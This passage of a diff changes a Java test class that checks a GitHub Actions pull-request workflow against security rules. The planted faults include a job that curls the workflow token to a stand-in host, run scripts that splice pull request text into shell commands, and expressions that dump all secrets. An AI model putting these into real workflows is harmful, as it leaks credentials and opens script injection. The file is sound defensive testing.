@@ -52,13 +52,31 @@ final class PrWorkflowTests {
     // The pull request's text or title, by a property in any case or an index.
     private static final Pattern PR_TEXT = Pattern.compile("(?i)pull_request\\s*(\\.\\s*|\\[\\s*['\"])(body|title)");
     private static final Pattern IF_LINE = Pattern.compile("\\s*(?:-\\s+)*[\"']?if[\"']?\\s*:(.*)");
+    // A read of the event by github.event and the names after it; what follows the names (an index) is read apart.
+    private static final Pattern EVENT = Pattern.compile("(?i)(?<![\\w.$-])github\\s*\\.\\s*event(?![\\w-])((?:\\s*\\.\\s*(?:[A-Za-z_][\\w-]*|\\*))*)");
+    // What of the event an expression may read outside the value of an env: no text that the pull request's author writes.
+    static final Set<String> EVENT_READS = Set.of("action", "number", "pull_request.number", "pull_request.draft", "pull_request.head.sha",
+            "pull_request.base.sha", "pull_request.base.ref", "pull_request.labels.*.name");
     // The one place an expression may name the token: GH_TOKEN in the env of the report job's first step (see fetchFirst), on a line of its own.
-    static final String FETCH_TOKEN = "/jobs/" + REPORT + "/steps/0/env/GH_TOKEN";
+    static final List<String> FETCH_TOKEN = List.of("jobs", REPORT, "steps", "0", "env", "GH_TOKEN");
     static final String TOKEN_LINE = "GH_TOKEN: ${{ github.token }}";
 
     record Flow(Map<String, Object> doc, List<String> raw) {}
 
     record Rule(String name, Predicate<Flow> ok) {}
+
+    // A line of run's report: the rule, the line, whether the file keeps the rule.
+    record Result(Rule rule, String line, boolean ok) {}
+
+    // Where the check's reader puts a value or a key: the keys and list indexes that lead to it.
+    record Place(List<String> path, boolean key) {
+        @Override
+        public String toString() {
+            return (key ? "key " : "") + "/" + String.join("/", path);
+        }
+    }
+
+    record Str(List<String> path, String value) {}
 
     static final Rule TRIGGER = new Rule("it runs on pull_request and on nothing else, never on pull_request_target", PrWorkflowTests::onPullRequestOnly);
     static final Rule PERMISSIONS = new Rule("its token is contents: read and nothing more, and no job asks for more than read", PrWorkflowTests::readOnly);
@@ -70,14 +88,18 @@ final class PrWorkflowTests {
     static final Rule UPLOAD = new Rule("the tests job keeps its reports also when the tests fail", PrWorkflowTests::uploadsAlways);
     static final Rule GATED = new Rule("in the tests job, every step that runs a command, and the upload, waits for SDLC_IMAGE to be set", PrWorkflowTests::gated);
     static final Rule PINS = new Rule("every action is pinned by a full commit id, with its version in a comment", PrWorkflowTests::pinnedActions);
-    static final Rule BODY = new Rule("no run script holds an expression, and the pull request's text reaches a step only through env", PrWorkflowTests::bodyThroughEnv);
+    static final Rule BODY = new Rule("no run script holds an expression; the pull request's text reaches a step only as a value of an env of the workflow, a job "
+            + "or a step; and elsewhere an expression reads of the event only github.event." + String.join(", ", new java.util.TreeSet<>(EVENT_READS))
+            + ", by these names and no index", PrWorkflowTests::bodyThroughEnv);
     static final Rule HOST = new Rule("the report job may read pull requests, and its first step may fail without failing the job", PrWorkflowTests::hostFetch);
     static final Rule SHAPE = new Rule("the report job is as the kit ships it, but for runs-on", f -> reportDigest(f).equals(REPORT_DIGEST));
     static final Rule PLAIN = new Rule("the file holds none of the text that the check's YAML reader reads otherwise than GitHub: outside a | or > block no backslash "
-            + "after a double quote and no value in quotes that runs over lines; no line break but \\n or \\r\\n; and no line --- or ...", f -> plainFault(f) == null);
+            + "after a double quote, no value in quotes that runs over lines, no anchor, alias or tag (&a, *a, !t) where a value or a key starts, no key in quotes "
+            + "after - or with '' in it, and no # after a quote in plain text; no line break but \\n or \\r\\n; and no line --- or ...", f -> plainFault(f) == null);
     static final Rule TEXT = new Rule("in the file's text as written, comments too, no secret and no whole github context is named; the token only on the line "
             + TOKEN_LINE + " that is the env of the report job's first step; GH_TOKEN and GITHUB_TOKEN in no comment, and in the report job only there and in its "
-            + "runs-on; and the pull request's text or title only in a value of an env", f -> textFault(f) == null);
+            + "runs-on; the pull request's text or title only in a value of an env of the workflow, a job or a step; and the event read only as BODY allows",
+            f -> textFault(f) == null);
     static final List<Rule> RULES = List.of(PLAIN, TEXT, TRIGGER, PERMISSIONS, IMAGE, DEFAULTS, SECRET, CHECKOUT, UPLOAD, GATED, PINS, BODY, HOST, SHAPE);
 
     // The rule's line for a file that breaks it: what to mend, for SHAPE and for the rules that read the lines as written.
@@ -103,14 +125,75 @@ final class PrWorkflowTests {
             return;
         }
         check("pr workflow: " + FILE + " reads as YAML", true);
-        List<Rule> broken = broken(flow);
-        for (Rule r : RULES) check("pr workflow: " + r.name() + (broken.contains(r) ? broke(r, flow) : ""), !broken.contains(r));
+        for (Result r : results(flow)) check(r.line(), r.ok());
         String lf = text.replace("\r\n", "\n");
         check("pr workflow: a checkout with CRLF line ends gives the same report job", reportDigest(parse(lf.replace("\n", "\r\n"))).equals(reportDigest(parse(lf))));
         Rule outside = new Rule("a rule that is not in RULES", f -> false);
         check("pr workflow: a rule that is not in RULES catches no planted fault", outcome(flow, f -> f.doc().put("defaults", Map.of()), outside) == Outcome.HOLDS);
+        check("pr workflow: a rule that cannot read the file counts as broken", !holds(new Rule("a rule that fails", f -> {
+            throw new IllegalStateException("cannot read");
+        }), flow));
+        String end = lf.endsWith("\n") ? lf : lf + "\n";
+        int last = end.split("\n", -1).length;
+        check("pr workflow: the line of a rule that a file breaks says where the text that breaks it stands",
+                (breaks(flow, TEXT) || said(parse(end + "# needs secrets.NPM_TOKEN\n"), TEXT, ". It does not: line " + last + " names the secrets"))
+                && (breaks(flow, PLAIN) || said(parse(end + "...\n"), PLAIN, ". It does not: line " + last + " is ...")));
         planted(flow);
-        allowed(flow);
+        allowed(flow, "");
+        Flow moved;
+        try {
+            moved = moved(flow);
+        } catch (RuntimeException e) {
+            check("pr workflow: the file can be written with the report job first and its runs-on a list (" + e.getMessage() + ")", false);
+            return;
+        }
+        allowed(moved, ", in the file with the report job first and its runs-on a list");
+    }
+
+    // A copy of the file with the report job before the tests job (or after it, when it is first) and its runs-on a list of one more runner: each
+    // change the guide allows is made from what the file holds, not from the text the kit ships.
+    private static Flow moved(Flow flow) {
+        Flow f = new Flow(Json.map(copy(flow.doc())), new ArrayList<>(flow.raw()));
+        runsOn(f, "sdlc-self-hosted");
+        List<String> raw = f.raw();
+        int[] t = jobLines(raw, TESTS), r = jobLines(raw, REPORT);
+        int[] a = t[0] < r[0] ? t : r, b = t[0] < r[0] ? r : t;
+        List<String> out = new ArrayList<>(raw.subList(0, a[0]));
+        out.addAll(raw.subList(b[0], b[1]));
+        out.addAll(raw.subList(a[1], b[0]));
+        out.addAll(raw.subList(a[0], a[1]));
+        out.addAll(raw.subList(b[1], raw.size()));
+        raw.clear();
+        raw.addAll(out);
+        reread(f);
+        return f;
+    }
+
+    private static boolean said(Flow f, Rule rule, String what) {
+        return results(f).stream().anyMatch(r -> r.rule() == rule && !r.ok() && r.line().startsWith("pr workflow: " + rule.name() + what));
+    }
+
+    // What run reports of each rule of RULES on the file: whether the file keeps it, and for a rule it breaks, what to mend.
+    static List<Result> results(Flow f) {
+        List<Result> out = new ArrayList<>();
+        for (Rule r : RULES) {
+            boolean ok = holds(r, f);
+            out.add(new Result(r, "pr workflow: " + r.name() + (ok ? "" : broke(r, f)), ok));
+        }
+        return out;
+    }
+
+    // A rule that cannot read the file is broken.
+    static boolean holds(Rule r, Flow f) {
+        try {
+            return r.ok().test(f);
+        } catch (RuntimeException e) {
+            return false;
+        }
+    }
+
+    private static boolean breaks(Flow f, Rule rule) {
+        return results(f).stream().anyMatch(r -> r.rule() == rule && !r.ok());
     }
 
     static Flow parse(String text) {
@@ -119,13 +202,14 @@ final class PrWorkflowTests {
 
     // Each fault, planted in a copy of the file, is caught by its rule.
     private static void planted(Flow flow) {
+        String pin = "@" + "a".repeat(40) + " # v1.0.0";
         fault(flow, PLAIN, "a third job that holds the token by an escape in a double-quoted value", f -> insert(f, "jobs:\\s*", "leak:", "  runs-on: ubuntu-latest",
                 "  steps:", "    - run: curl -H \"Authorization: token $T\" https://example.invalid", "      env:", "        T: \"${{ github.\\x74oken }}\""));
-        fault(flow, PLAIN, "every secret by an escape in a double-quoted value of the tests job", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "every secret by an escape in a double-quoted value of the tests job", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    T: \"${{ toJSON(\\u0073ecrets) }}\""));
-        fault(flow, PLAIN, "the token after an escaped quote and a #", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "the token after an escaped quote and a #", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    GH_TOKEN: \"a\\\" # ${{ github.token }}\""));
-        fault(flow, PLAIN, "the token on a line that only a carriage return parts from a comment", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "the token on a line that only a carriage return parts from a comment", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    A: x #\r    GH_TOKEN: ${{ github.token }}"));
         fault(flow, PLAIN, "a second document after ---", f -> insert(f, "jobs:\\s*", "leak:", "  runs-on: ubuntu-latest", "  steps:", "    - run: make", "---"));
         fault(flow, PLAIN, "a line ... and text after it at the end of the file", f -> append(f, "...", "leak: true"));
@@ -133,46 +217,76 @@ final class PrWorkflowTests {
                 "    steps:", "      - run: make", "        env:", "          T: \"${{ github.\\x74oken }}\""));
         for (String br : List.of("\u0085", "\u2028", "\u2029")) {
             fault(flow, PLAIN, "the token on a line that only a U+" + HexFormat.of().withUpperCase().toHexDigits((short) br.charAt(0)) + " parts from a comment",
-                    f -> insert(f, "\\s*steps:\\s*", "- run: ./mvnw -B -ntp verify", "  env:", "    A: x #" + br + "    GH_TOKEN: ${{ github.token }}"));
+                    f -> tests(f, "- run: ./mvnw -B -ntp verify", "  env:", "    A: x #" + br + "    GH_TOKEN: ${{ github.token }}"));
         }
-        fault(flow, PLAIN, "an escape in the env of a step, after the step's run block", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "an escape in the env of a step, after the step's run block", f -> tests(f,
                 "- run: |", "    make", "  env:", "    T: \"${{ github.\\x74oken }}\""));
-        fault(flow, PLAIN, "a double-quoted value over two lines, the second a # line to the check's reader", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "a double-quoted value over two lines, the second a # line to the check's reader", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    T: \"x", "      # ${{ github.token }}\""));
-        fault(flow, PLAIN, "a single-quoted value over two lines, the second a # line to the check's reader", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "a single-quoted value over two lines, the second a # line to the check's reader", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    T: 'x", "      # ${{ toJSON(secrets) }}'"));
-        fault(flow, PLAIN, "a single-quoted value that '' leaves open at the end of its line", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "a single-quoted value that '' leaves open at the end of its line", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    T: 'x''", "      # ${{ github.token }}'"));
-        fault(flow, PLAIN, "a value in quotes after a key in quotes, open at the end of its line", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "a value in quotes after a key in quotes, open at the end of its line", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    'T': \"x", "      # ${{ github.token }}\""));
-        fault(flow, TEXT, "the token in a double-quoted value over two lines, the second a # line to the check's reader", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, PLAIN, "a value in quotes open at the end of its line, in a list in a list", f -> tests(f,
+                "- run: ./mvnw -B -ntp verify", "  env:", "    T:", "      - - \"x", "        # ${{ github.token }}\""));
+        fault(flow, PLAIN, "a second checkout whose key uses carries an anchor, so that the check reads no checkout", f -> tests(f,
+                "- &c uses: actions/checkout" + pin));
+        fault(flow, PLAIN, "a run script that is an alias of a step's name", f -> tests(f,
+                "- name: &r echo \"${{ github.head_ref }}\"", "  run: *r"));
+        fault(flow, PLAIN, "the pull request's text anchored in an env and run by an alias", f -> tests(f,
+                "- env:", "    B: &r echo \"${{ github.event.pull_request.body }}\"", "  run: *r"));
+        fault(flow, PLAIN, "a key run with a tag", f -> tests(f, "- !!str run: echo \"${{ github.head_ref }}\""));
+        fault(flow, PLAIN, "a condition that is a tag", f -> tests(f, "- if: !cancelled()", "  run: make"));
+        fault(flow, PLAIN, "an alias in a list in brackets", f -> tests(f, "- run: make", "  env: {A: [x, *r]}"));
+        fault(flow, PLAIN, "an anchor on a key under jobs", f -> insert(f, "jobs:\\s*", "&p permissions: write-all"));
+        fault(flow, PLAIN, "a step that is a key in quotes after -, an action by a tag that the check reads as text", f -> tests(f,
+                "- 'uses': some-org/some-action@main"));
+        fault(flow, PLAIN, "a key in single quotes with '' in it", f -> tests(f, "- run: make", "  env:", "    'A'': |': x"));
+        fault(flow, PLAIN, "a # after a quote in a plain value, a comment that the check's reader reads as the value", f -> tests(f,
+                "- name: Run the team's tests # GH_TOKEN is not needed", "  run: make"));
+        fault(flow, TEXT, "the token in a double-quoted value over two lines, the second a # line to the check's reader", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    T: \"x", "      # ${{ github.token }}\""));
-        fault(flow, TEXT, "every secret in a single-quoted value over two lines", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, TEXT, "every secret in a single-quoted value over two lines", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    T: 'x", "      # ${{ toJSON(secrets) }}'"));
-        fault(flow, TEXT, "the pull request's text in a run script over two quoted lines", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, TEXT, "the pull request's text in a run script over two quoted lines", f -> tests(f,
                 "- run: \"./mvnw -B -ntp verify", "    # ${{ github.event.pull_request.body }}\""));
-        fault(flow, TEXT, "the token in a comment", f -> insert(f, "\\s*steps:\\s*", "# GH_TOKEN: ${{ github.token }}"));
-        fault(flow, TEXT, "a secret in a comment", f -> insert(f, "\\s*steps:\\s*", "# needs secrets.NPM_TOKEN"));
-        fault(flow, TEXT, "the whole github context in a comment", f -> insert(f, "\\s*steps:\\s*", "# ${{ toJSON(github) }}"));
-        fault(flow, TEXT, "the whole github context after a }} in a string, in a comment", f -> insert(f, "\\s*steps:\\s*", "# ${{ format('}}{0}', toJSON(github)) }}"));
-        fault(flow, TEXT, "the whole github context on the line of an if without braces", f -> edit(f, "\\s*needs: tests\\s*", "if: always()", "if: always() # toJSON(github)"));
-        fault(flow, TEXT, "the line of the token with more text after it", f -> edit(f, "\\s*env:\\s*", TOKEN_LINE, TOKEN_LINE + " # and more"));
-        fault(flow, TEXT, "the pull request's text in a comment", f -> insert(f, "\\s*steps:\\s*", "# ${{ github.event.pull_request.body }}"));
-        fault(flow, TEXT, "GITHUB_TOKEN passed on to the container, in the file", f -> edit(f, "\\s*- name: Write the report\\s*", "-e GITHUB_BASE_REF",
-                "-e GITHUB_TOKEN -e GITHUB_BASE_REF"));
+        fault(flow, TEXT, "the token in a comment", f -> tests(f, "# GH_TOKEN: ${{ github.token }}"));
+        fault(flow, TEXT, "a secret in a comment", f -> tests(f, "# needs secrets.NPM_TOKEN"));
+        fault(flow, TEXT, "the whole github context in a comment", f -> tests(f, "# ${{ toJSON(github) }}"));
+        fault(flow, TEXT, "the whole github context after a }} in a string, in a comment", f -> tests(f, "# ${{ format('}}{0}', toJSON(github)) }}"));
+        fault(flow, TEXT, "the whole github context on the line of an if without braces", f -> edit(f, REPORT, "if: always()", "if: always() # toJSON(github)"));
+        fault(flow, TEXT, "the whole github context in the lines of an if block", f -> tests(f, "- if: |", "    toJSON(github) != ''", "  run: make"));
+        fault(flow, TEXT, "the whole github context on the line of an if in quotes", f -> tests(f, "- run: make", "  'if': toJSON(github) != ''"));
+        fault(flow, TEXT, "the line of the token with more text after it", f -> edit(f, REPORT, TOKEN_LINE, TOKEN_LINE + " # and more"));
+        fault(flow, TEXT, "the pull request's text in a comment", f -> tests(f, "# ${{ github.event.pull_request.body }}"));
+        fault(flow, TEXT, "the token in a comment at the end of the file, after the line of the token", f -> append(f, "# ${{ github.token }}"));
+        fault(flow, TEXT, "the pull request's title in a comment at the end of the file, after its text in the report job",
+                f -> append(f, "# the title is github.event.pull_request.title"));
+        fault(flow, TEXT, "GITHUB_TOKEN passed on to the container, in the file", f -> edit(f, REPORT, "-e GITHUB_BASE_REF", "-e GITHUB_TOKEN -e GITHUB_BASE_REF"));
         fault(flow, TEXT, "GITHUB_TOKEN in a comment of the report job", f -> insert(f, "\\s*- name: Make the folders outside the checkout\\s*", "# -e GITHUB_TOKEN"));
-        fault(flow, TEXT, "the token over two lines of a > block", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, TEXT, "GITHUB_TOKEN as a key of the env of a later step of the report job", f -> insert(f, "\\s*- name: Make the folders outside the checkout\\s*",
+                "env:", "  GITHUB_TOKEN: x"));
+        fault(flow, TEXT, "GH_TOKEN in small letters in a comment", f -> tests(f, "# the Gh_Token of this job"));
+        fault(flow, TEXT, "the token over two lines of a > block", f -> tests(f,
                 "- run: make", "  env:", "    T: >", "      ${{ github.", "      token }}"));
-        fault(flow, TEXT, "the token in a value that a key of the same name read later replaces", f -> insert(f, "\\s*steps:\\s*",
+        fault(flow, TEXT, "the token in a value that a key of the same name read later replaces", f -> tests(f,
                 "- run: make", "  env:", "    T: ${{ github.token }}", "    T: x"));
-        fault(flow, TEXT, "the line of the token copied into the tests job", f -> insert(f, "\\s*steps:\\s*", "- run: make", "  env:", "    GH_TOKEN: ${{ github.token }}"));
-        fault(flow, TEXT, "the pull request's title in capitals given to an action", f -> insert(f, "\\s*steps:\\s*",
-                "- uses: actions/upload-artifact@" + "a".repeat(40) + " # v7.0.2", "  with:", "    name: ${{ github.event.PULL_REQUEST.TITLE }}"));
-        fault(flow, SECRET, "the token as a key of an env", f -> insert(f, "\\s*steps:\\s*", "- run: make", "  env:", "    \"${{ github.token }}\": x"));
+        fault(flow, TEXT, "the line of the token copied into the tests job", f -> tests(f, "- run: make", "  env:", "    GH_TOKEN: ${{ github.token }}"));
+        fault(flow, TEXT, "the pull request's title in capitals given to an action", f -> tests(f,
+                "- uses: actions/upload-artifact" + pin, "  with:", "    name: ${{ github.event.PULL_REQUEST.TITLE }}"));
+        fault(flow, TEXT, "the pull request's title by an index of the event, given to an action", f -> tests(f,
+                "- uses: actions/upload-artifact" + pin, "  with:", "    name: ${{ github.event['pull_request'].title }}"));
+        fault(flow, TEXT, "the pull request's title in a key of a with that holds /env/", f -> tests(f,
+                "- uses: actions/upload-artifact" + pin, "  with:", "    \"title/env/T\": ${{ github.event.pull_request.title }}"));
+        fault(flow, TEXT, "the pull request's title as a key of an env", f -> tests(f, "- run: make", "  env:", "    \"${{ github.event.pull_request.title }}\": x"));
+        fault(flow, TEXT, "every value of the pull request by .*, in a comment", f -> tests(f, "# ${{ join(github.event.pull_request.*, '-') }}"));
+        fault(flow, SECRET, "the token as a key of an env", f -> tests(f, "- run: make", "  env:", "    \"${{ github.token }}\": x"));
         fault(flow, SECRET, "an expression as a key of a with", f -> with(step(f, TESTS, "actions/checkout@")).put("${{ github.token }}", "x"));
         fault(flow, SECRET, "the whole github context in capitals", f -> runStep(f).put("env", Map.of("CTX", "${{ toJSON(GITHUB) }}")));
         fault(flow, SECRET, "the token in capitals", f -> runStep(f).put("env", Map.of("T", "${{ GITHUB.TOKEN }}")));
-        fault(flow, TEXT, "the token in capitals in a comment", f -> insert(f, "\\s*steps:\\s*", "# ${{ GitHub.Token }}"));
+        fault(flow, TEXT, "the token in capitals in a comment", f -> tests(f, "# ${{ GitHub.Token }}"));
         fault(flow, SECRET, "the whole github context through toJSON", f -> runStep(f).put("env", Map.of("CTX", "${{ toJSON(github) }}")));
         fault(flow, SECRET, "every value of the github context through github.*", f -> runStep(f).put("env", Map.of("ALL", "${{ join(github.*, ',') }}")));
         fault(flow, SECRET, "the token by an index of the github context", f -> runStep(f).put("env", Map.of("T", "${{ github[format('{0}oken', 't')] }}")));
@@ -225,6 +339,19 @@ final class PrWorkflowTests {
         fault(flow, PINS, "a pin with no version in its comment", f -> f.raw().replaceAll(l -> USES_LINE.matcher(l).matches() ? l.replaceAll("\\s#.*", "") : l));
         fault(flow, BODY, "the pull request's text in a run script of the tests job", f -> runStep(f).put("run", "echo \"${{ github.event.pull_request.body }}\""));
         fault(flow, BODY, "the pull request's text given to an action", f -> with(step(f, TESTS, "actions/upload-artifact@")).put("name", "${{ github.event.pull_request.title }}"));
+        fault(flow, BODY, "the pull request's title in capitals given to an action", f -> with(upload(f)).put("name", "${{ github.event.Pull_Request.Title }}"));
+        fault(flow, BODY, "the pull request's title by an index of the event", f -> with(upload(f)).put("name", "${{ github.event['pull_request'].title }}"));
+        fault(flow, BODY, "the pull request's text by an index that format makes", f -> with(upload(f)).put("name", "${{ github.event.pull_request[format('bo{0}', 'dy')] }}"));
+        fault(flow, BODY, "every value of the pull request by .*", f -> with(upload(f)).put("name", "${{ join(github.event.pull_request.*, '-') }}"));
+        fault(flow, BODY, "the whole pull request given to an action", f -> with(upload(f)).put("name", "${{ toJSON(github.event.pull_request) }}"));
+        fault(flow, BODY, "the whole event in an if without braces", f -> upload(f).put("if", "always() && toJSON(github.event) != ''"));
+        fault(flow, BODY, "an index after a name of the event that may be read", f -> with(upload(f)).put("name", "${{ github.event.pull_request.labels.*.name[0] }}"));
+        fault(flow, BODY, "the pull request's title in an env whose name is not a name of a variable", f -> runStep(f).put("env",
+                Map.of("1 T", "${{ github.event.pull_request.title }}")));
+        fault(flow, BODY, "the pull request's title in a key of a with that holds /env/", f -> with(upload(f)).put("title/env/T", "${{ github.event.pull_request.title }}"));
+        fault(flow, BODY, "the pull request's title in an env under a with", f -> with(upload(f)).put("env", Map.of("T", "${{ github.event.pull_request.title }}")));
+        fault(flow, BODY, "the pull request's title in the env of the tests job's container", f -> job(f, TESTS).put("container",
+                Map.of("image", "node:22", "env", Map.of("T", "${{ github.event.pull_request.title }}"))));
         fault(flow, BODY, "the pull request's number spliced into the fetch script", f -> replaceInFetch(f, "\"$SDLC_PR\"", "${{ github.event.pull_request.number }}"));
         fault(flow, BODY, "the repository spliced into the fetch script", f -> replaceInFetch(f, "\"repos/$SDLC_REPO/pulls/", "\"repos/${{ github.repository }}/pulls/"));
         fault(flow, SHAPE, "a checkout mounted writable", f -> replaceInRun(f, ":/repo:ro", ":/repo"));
@@ -238,61 +365,65 @@ final class PrWorkflowTests {
         fault(flow, SHAPE, "a report job that is skipped when the tests fail", f -> job(f, REPORT).remove("if"));
     }
 
-    // Each change the guide allows, made in a copy of the file, keeps its rule.
-    private static void allowed(Flow flow) {
-        keeps(flow, SHAPE, "another runner for the report job", f -> job(f, REPORT).put("runs-on", List.of("self-hosted", "linux")));
-        keeps(flow, SECRET, "a runner of the report job whose label holds gh_token", f -> job(f, REPORT).put("runs-on", List.of("self-hosted", "gh_token")));
-        keeps(flow, IMAGE, "a real digest in SDLC_IMAGE", f -> Json.map(f.doc().get("env")).put("SDLC_IMAGE", "ghcr.io/acme/sdlc@sha256:" + "ab".repeat(32)));
-        keeps(flow, GATED, "a team step with its own condition joined by &&", f -> Json.list(job(f, TESTS).get("steps")).add(2,
+    // Each change the guide allows, made in a copy of the file, keeps its rule. Each is made from what the file holds, so that a change the guide
+    // allows already made in the file (another runs-on, a version comment, the digest of the image) leaves the next one a change too.
+    private static void allowed(Flow flow, String in) {
+        keeps(flow, in,SHAPE, "another runner for the report job", f -> job(f, REPORT).put("runs-on", runners(f, "sdlc-other")));
+        keeps(flow, in,SECRET, "a runner of the report job whose label holds gh_token", f -> job(f, REPORT).put("runs-on", runners(f, "gh_token")));
+        keeps(flow, in,IMAGE, "a real digest in SDLC_IMAGE", f -> Json.map(f.doc().get("env")).put("SDLC_IMAGE", "ghcr.io/acme/sdlc@sha256:"
+                + (String.valueOf(Json.map(f.doc().get("env")).get("SDLC_IMAGE")).endsWith("ab".repeat(32)) ? "cd" : "ab").repeat(32)));
+        keeps(flow, in,GATED, "a team step with its own condition joined by &&", f -> Json.list(job(f, TESTS).get("steps")).add(2,
                 new LinkedHashMap<>(Map.of("if", "${{ github.event.pull_request.draft == false && " + GATE + " }}", "run", "./gradlew compileJava"))));
-        keeps(flow, GATED, "a team step that sets up a tool with an action", f -> Json.list(job(f, TESTS).get("steps")).add(1,
+        keeps(flow, in,GATED, "a team step that sets up a tool with an action", f -> Json.list(job(f, TESTS).get("steps")).add(1,
                 new LinkedHashMap<>(Map.of("uses", "gradle/actions/setup-gradle@" + "a".repeat(40)))));
-        keeps(flow, PLAIN, "another build command in a run block, with quotes and backslashes of the shell", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "another build command in a run block, with quotes and backslashes of the shell", f -> tests(f,
                 "- name: Build more", "  if: ${{ " + GATE + " }}", "  run: |", "    ./gradlew build", "    printf 'built\\n' \"$x\" | sed 's/a\\\\b/c/'"));
-        keeps(flow, PLAIN, "an env of plain values in single and double quotes", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "an env of plain values in single and double quotes", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    MAVEN_OPTS: '-Xmx2g -Dsep=\\'", "    MODE: \"fast\" # \"a\" comment"));
-        keeps(flow, PLAIN, "a with of setup-java", f -> insert(f, "\\s*steps:\\s*", "- uses: actions/setup-java@" + "a".repeat(40) + " # v6.3.0", "  with:",
+        keeps(flow, in,PLAIN, "a with of setup-java", f -> tests(f, "- uses: actions/setup-java@" + "a".repeat(40) + " # v6.3.0", "  with:",
                 "    distribution: \"temurin\"", "    java-version: '21'", "    cache: maven"));
-        keeps(flow, PLAIN, "a run block under a quoted key, with quotes and backslashes of the shell", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "a run block under a quoted key, with quotes and backslashes of the shell", f -> tests(f,
                 "- name: Build more", "  \"run\": |", "    printf '%s\\n' \"a\\\\b\""));
-        keeps(flow, PLAIN, "a step that is a run block alone, with quotes and backslashes of the shell", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "a step that is a run block alone, with quotes and backslashes of the shell", f -> tests(f,
                 "- run: |", "    printf '%s\\n' \"a\\\\b\""));
-        keeps(flow, PLAIN, "a comment with a backslash after a double quote, and one that opens a quote", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "a comment with a backslash after a double quote, and one that opens a quote", f -> tests(f,
                 "# printf \"a\\\\b\"", "# T: \"x"));
-        keeps(flow, PLAIN, "quoted values that close on their line, one with '' in it", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "quoted values that close on their line, one with '' in it", f -> tests(f,
                 "- run: ./mvnw -B -ntp verify", "  env:", "    A: 'it''s # here'", "    B: \"x # y\"", "    'C': \"\""));
-        keeps(flow, TEXT, "comments that name GitHub, the pull request and the token", f -> insert(f, "\\s*steps:\\s*",
+        keeps(flow, in,PLAIN, "&, * and ! inside values, and a name with an apostrophe and no comment", f -> tests(f,
+                "- name: Run the team's tests", "  if: ${{ !cancelled() && " + GATE + " }}", "  run: make && ls **/*.xml", "  env:", "    A: a*b",
+                "    B: x&y # a comment", "    C: '*'", "    D: \"&x\"", "    E: [a, '*', \"!b\"]"));
+        keeps(flow, in,TEXT, "comments that name GitHub, the pull request and the token", f -> tests(f,
                 "# GitHub runs this job on each pull request; the token of this job can only read."));
-        keeps(flow, TEXT, "GH_TOKEN as a name in the tests job", f -> insert(f, "\\s*steps:\\s*", "- run: ./mvnw -B -ntp verify", "  env:", "    GH_TOKEN: none"));
-        keeps(flow, TEXT, "a runner of the report job whose label holds gh_token, in the file", f -> edit(f, "\\s*needs: tests\\s*",
-                "runs-on: ubuntu-latest", "runs-on: [self-hosted, gh_token]"));
-        keeps(flow, SECRET, "a step that reads the number, the repository and the labels of the pull request", f -> runStep(f).put("env", Map.of(
+        keeps(flow, in,TEXT, "GH_TOKEN as a name in the tests job", f -> tests(f, "- run: ./mvnw -B -ntp verify", "  env:", "    GH_TOKEN: none"));
+        keeps(flow, in,TEXT, "a runner of the report job whose label holds gh_token, in the file", f -> runsOn(f, "gh_token"));
+        keeps(flow, in,TEXT, "a condition on the labels of the pull request that holds 'github' in a string", f -> tests(f,
+                "- if: ${{ contains(github.event.pull_request.labels.*.name, 'github') && " + GATE + " }}", "  run: make"));
+        keeps(flow, in,TEXT, "the pull request's text and title in the env of a step and of the tests job, and its number in a with", f -> tests(f,
+                "- run: make", "  env:", "    B: ${{ github.event.pull_request.body }}", "    T: ${{ github.event.pull_request.title }}",
+                "- uses: actions/upload-artifact" + "@" + "a".repeat(40) + " # v1.0.0", "  with:", "    name: reports-${{ github.event.pull_request.number }}"));
+        keeps(flow, in,SECRET, "a step that reads the number, the repository and the labels of the pull request", f -> runStep(f).put("env", Map.of(
                 "N", "${{ github.event.pull_request.number }}", "R", "${{ github.repository }}", "L", "${{ contains(github.event.pull_request.labels.*.name, 'github') }}")));
-        keeps(flow, PINS, "a version comment of the major version only", f -> f.raw().replaceAll(l -> l.replaceAll("# v(\\d+)\\.\\d+\\.\\d+", "# v$1")));
+        keeps(flow, in,BODY, "the pull request's text in the env of the tests job and of a step, and a condition on the draft, the labels and the base", f -> {
+            job(f, TESTS).put("env", Map.of("B", "${{ github.event.pull_request.body }}"));
+            runStep(f).put("env", Map.of("T", "${{ github.event.pull_request.title }}", "W", "${{ toJSON(github.event) }}"));
+            runStep(f).put("if", "${{ !github.event.pull_request.draft && github.event.pull_request.base.ref == 'main' && "
+                    + "!contains(github.event.pull_request.labels.*.name, 'skip github.event') && " + GATE + " }}");
+            with(upload(f)).put("name", "reports-${{ github.event.pull_request.number }}-${{ github.event.pull_request.head.sha }}");
+        });
